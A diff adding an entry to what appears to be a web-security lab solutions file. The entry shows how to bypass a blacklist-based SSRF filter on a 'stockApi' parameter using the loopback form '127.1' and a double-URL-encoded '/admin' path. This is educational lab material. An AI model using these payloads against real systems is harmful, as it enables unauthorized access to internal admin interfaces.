@@ -621,6 +621,24 @@ Referer: http://BURP-COLLABORATOR-SUBDOMAIN
 
 ---
 
+### SSRF with blacklist-based input filter
+
+**Methodology:** `stockApi` blocks `127.0.0.1` and `localhost`. Bypass with an alternative loopback representation (`127.1`), and bypass the `/admin` block by double-URL-encoding a character (`a` → `%2561`).
+
+**Payload(s):**
+
+Loopback bypass:
+```
+http://127.1/
+```
+
+Reach admin with double-URL-encoded `a`:
+```
+http://127.1/%2561dmin
+```
+
+---
+
 ## Web cache poisoning
 
 ### Web cache poisoning via an unkeyed query parameter
